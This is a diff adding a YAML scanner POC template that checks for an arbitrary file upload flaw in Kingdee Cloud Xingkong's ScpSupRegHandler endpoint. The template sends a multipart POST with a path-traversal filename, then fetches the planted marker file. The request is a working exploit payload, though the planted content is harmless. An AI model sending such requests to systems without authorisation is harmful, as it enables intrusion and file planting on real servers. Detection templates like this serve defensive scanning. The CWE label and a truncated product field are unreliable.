@@ -1,0 +1,97 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2405
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /k3cloud/SRM/ScpSupRegHandler
+    Headers: 'Content-Type: multipart/form-data; boundary=Tss1234567'
+    PostData: |-
+      --Tss1234567
+      Content-Disposition: form-data; name="dbId_v"
+
+      .
+      --Tss1234567
+      Content-Disposition: form-data; name="FID"
+
+      2022
+      --Tss1234567
+      Content-Disposition: form-data; name="FAtt"; filename="../../../../uploadfiles/Tss12.txt."
+      Content-Type: text/plain
+
+      TssR4ndStr
+
+      --Tss1234567--
+    AdditionalParams: ""
+    Remark: 第1步：来源 POC 原始请求（匹配语义原样保留）
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /K3Cloud/uploadfiles/Tss12.txt
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第2步：来源 POC 原始请求（匹配语义原样保留）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: 1
+    Target: status
+    Condition: equals
+    Content: "200"
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: TssR4ndStr
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 金蝶云星空-scpsupreghandler-任意文件上传_exp
+    Description: |-
+      判定依据：状态码 200；响应体包含 TssR4ndStr（沿用来源 POC 的匹配语义）。
+      特征随目标版本/部署变化时可能漏报；命中后建议人工复核确认。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: kingdee-yxk-scpsupreghandler-fileupload
+  en:
+    Name: kingdee-yxk-scpsupreghandler-fileupload
+    Description: |-
+      Judged with the source POC match semantics: status == 200 and response contains "TssR4ndStr".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: kingdee-yxk-scpsupreghan
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
